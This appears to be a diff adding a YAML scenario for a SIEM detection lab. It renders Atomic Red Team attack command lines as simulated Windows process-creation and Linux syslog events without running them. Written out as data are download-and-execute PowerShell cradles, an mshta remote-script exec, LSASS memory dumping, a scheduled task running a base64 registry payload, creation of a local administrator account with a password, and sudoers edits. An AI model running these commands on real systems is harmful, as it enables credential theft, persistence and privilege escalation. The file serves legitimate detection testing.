@@ -1,0 +1,150 @@
+# Per-technique mini-scenario ported from redcanaryco/atomic-red-team (MIT,
+# Copyright (c) 2018 Red Canary, Inc.). Each stage is one ATT&CK (sub-)technique;
+# every step's command line is the real `executor.command` from that technique's
+# atomic tests, with #{input_argument} placeholders resolved to lab defaults and
+# mapped onto our platform-independent ops (win_proc_create / linux_log).
+# See THIRD-PARTY-NOTICES.md and licenses/atomic-red-team-MIT.txt.
+# dev/lab-only: renders the commands an attacker WOULD run; it does not run them.
+name: atomic-red-team
+description: >
+  Atomic Red Team technique catalog as a walk-through: PowerShell download
+  cradles (T1059.001), LSASS dumping (T1003.001), scheduled-task persistence
+  (T1053.005), local account creation (T1136.001) and sudo/sudoers abuse
+  (T1548.003). Each stage carries its ATT&CK T-ID; steps are the atomics' real
+  commands. Fires Windows 4688 process-create and Linux syslog on any SIEM.
+modality: events
+
+stages:
+  - id: 1
+    name: powershell
+    mitre: [T1059.001]
+    note: >
+      T1059.001 PowerShell. BloodHound collection, an MsXml COM download cradle,
+      and an mshta script:URL exec — atomics [1], [5], [7].
+    gap_after: 5
+    steps:
+      - do: win_proc_create
+        host: WS-ART-01
+        user: art.tester
+        proc: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        parent: 'C:\Windows\explorer.exe'
+        cmdline: 'powershell.exe -Command "import-module ExternalPayloads\SharpHound.ps1; Invoke-BloodHound -OutputDirectory $env:Temp"'
+        pause: 2
+      - do: win_proc_create
+        host: WS-ART-01
+        user: art.tester
+        proc: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        parent: 'C:\Windows\System32\cmd.exe'
+        cmdline: 'powershell.exe -exec bypass -noprofile "$comMsXml=New-Object -ComObject MsXml2.ServerXmlHttp;$comMsXml.Open(''GET'',''https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt'',$False);$comMsXml.Send();IEX $comMsXml.ResponseText"'
+        pause: 2
+      - do: win_proc_create
+        host: WS-ART-01
+        user: art.tester
+        proc: 'C:\Windows\System32\mshta.exe'
+        parent: 'C:\Windows\System32\cmd.exe'
+        cmdline: 'cmd.exe /c "mshta.exe javascript:a=GetObject(''script:https://example.com/T1059.sct'').Exec();close()"'
+
+  - id: 2
+    name: credential_access
+    mitre: [T1003.001]
+    note: >
+      T1003.001 LSASS Memory. ProcDump full dump, then the comsvcs.dll MiniDump
+      LOLBIN — atomics [0] and [1].
+    gap_after: 5
+    steps:
+      - do: win_proc_create
+        host: WS-ART-01
+        user: art.tester
+        proc: 'C:\ExternalPayloads\procdump.exe'
+        parent: 'C:\Windows\System32\cmd.exe'
+        cmdline: '"C:\ExternalPayloads\procdump.exe" -accepteula -ma lsass.exe C:\Windows\Temp\lsass_dump.dmp'
+        pause: 3
+      - do: win_proc_create
+        host: WS-ART-01
+        user: art.tester
+        proc: 'C:\Windows\System32\rundll32.exe'
+        parent: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        cmdline: 'C:\Windows\System32\rundll32.exe C:\windows\System32\comsvcs.dll, MiniDump (Get-Process lsass).id $env:TEMP\lsass-comsvcs.dmp full'
+
+  - id: 3
+    name: persistence
+    mitre: [T1053.005]
+    note: >
+      T1053.005 Scheduled Task. On-logon/on-startup startup tasks, then a task
+      that decodes a base64 payload from the registry — atomics [0] and [6].
+    gap_after: 5
+    steps:
+      - do: win_proc_create
+        host: WS-ART-01
+        user: art.tester
+        proc: 'C:\Windows\System32\schtasks.exe'
+        parent: 'C:\Windows\System32\cmd.exe'
+        cmdline: 'schtasks /create /tn "T1053_005_OnLogon" /sc onlogon /tr "cmd.exe /c calc.exe"'
+        pause: 2
+      - do: win_proc_create
+        host: WS-ART-01
+        user: art.tester
+        proc: 'C:\Windows\System32\reg.exe'
+        parent: 'C:\Windows\System32\cmd.exe'
+        cmdline: 'reg add HKCU\SOFTWARE\ATOMIC-T1053.005 /v test /t REG_SZ /d cGluZyAxMjcuMC4wLjE= /f'
+        pause: 1
+      - do: win_proc_create
+        host: WS-ART-01
+        user: art.tester
+        proc: 'C:\Windows\System32\schtasks.exe'
+        parent: 'C:\Windows\System32\cmd.exe'
+        cmdline: 'schtasks.exe /Create /F /TN "ATOMIC-T1053.005" /TR "cmd /c start /min \"\" powershell.exe -Command IEX([Text.Encoding]::ASCII.GetString([Convert]::FromBase64String((Get-ItemProperty HKCU:\SOFTWARE\ATOMIC-T1053.005).test)))" /sc onlogon'
+
+  - id: 4
+    name: create_account
+    mitre: [T1136.001]
+    note: >
+      T1136.001 Local Account. Windows admin user via net.exe, plus a Linux
+      service account via useradd — atomics [7] and [0].
+    gap_after: 5
+    steps:
+      - do: win_proc_create
+        host: WS-ART-01
+        user: art.tester
+        proc: 'C:\Windows\System32\net.exe'
+        parent: 'C:\Windows\System32\cmd.exe'
+        cmdline: 'net user /add "art_admin" "Passw0rd!2026"'
+        pause: 1
+      - do: win_proc_create
+        host: WS-ART-01
+        user: art.tester
+        proc: 'C:\Windows\System32\net.exe'
+        parent: 'C:\Windows\System32\cmd.exe'
+        cmdline: 'net localgroup administrators "art_admin" /add'
+        pause: 2
+      - do: linux_log
+        host: srv-lab01
+        pri: 86
+        prog: "useradd[8801]"
+        msg: "new user: name=art_svc, UID=999, GID=999, home=/home/art_svc, shell=/bin/bash, from=useradd -M -N -r -s /bin/bash -c evil_account art_svc"
+
+  - id: 5
+    name: privilege_escalation
+    mitre: [T1548.003]
+    note: >
+      T1548.003 Sudo and Sudo Caching. Enumerate sudoers, then set an unlimited
+      sudo cache timeout — atomics [0] and [2].
+    gap_after: 0
+    steps:
+      - do: linux_log
+        host: srv-lab01
+        pri: 86
+        prog: sudo
+        msg: "  art.tester : TTY=pts/0 ; PWD=/home/art.tester ; USER=root ; COMMAND=/usr/bin/cat /etc/sudoers"
+        pause: 2
+      - do: linux_log
+        host: srv-lab01
+        pri: 86
+        prog: sudo
+        msg: "  art.tester : TTY=pts/0 ; PWD=/home/art.tester ; USER=root ; COMMAND=/usr/bin/sed -i s/env_reset.*$/env_reset,timestamp_timeout=-1/ /etc/sudoers"
+        pause: 1
+      - do: linux_log
+        host: srv-lab01
+        pri: 86
+        prog: sudo
+        msg: "  art.tester : TTY=pts/0 ; PWD=/home/art.tester ; USER=root ; COMMAND=/usr/sbin/visudo -c -f /etc/sudoers"
